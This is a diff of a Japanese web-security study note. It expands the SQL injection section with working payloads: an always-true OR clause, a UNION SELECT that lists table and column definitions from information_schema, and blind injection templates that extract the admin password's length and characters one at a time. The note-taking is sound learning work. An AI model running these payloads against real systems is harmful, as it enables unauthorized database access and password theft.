@@ -77,8 +77,15 @@ XMLHttpRequestを用いて異なるオリジンに相手側の許可なしに送
 - HttpOnly属性
 ## SQL Injection
 ### テクニック
-- `' OR 0=0 -- `
-- INFORMATION_SCHEMAからusers表の定義を取得
+- 常に真  
+`' OR 0=0 -- `
+- INFORMATION_SCHEMA  
+`UNION SELECT table_name, column_name, data_type, NULL, NULL, NULL, NULL FROM information_schema.columns ORDER BY 1 -- `
+- Blind SQL Injection
+  - 文字数`%d`を取得  
+  `' OR (SELECT length(pass) FROM user WHERE id = 'admin') > %d -- `
+  - `%d`番目の文字`%c`を取得  
+  `' OR substr((SELECT pass FROM user WHERE id = 'admin'), %d, 1) = %c -- `
 ### 影響
 - エラーメッセージ経由の情報漏洩
 - UNION SELECTを用いた情報漏洩
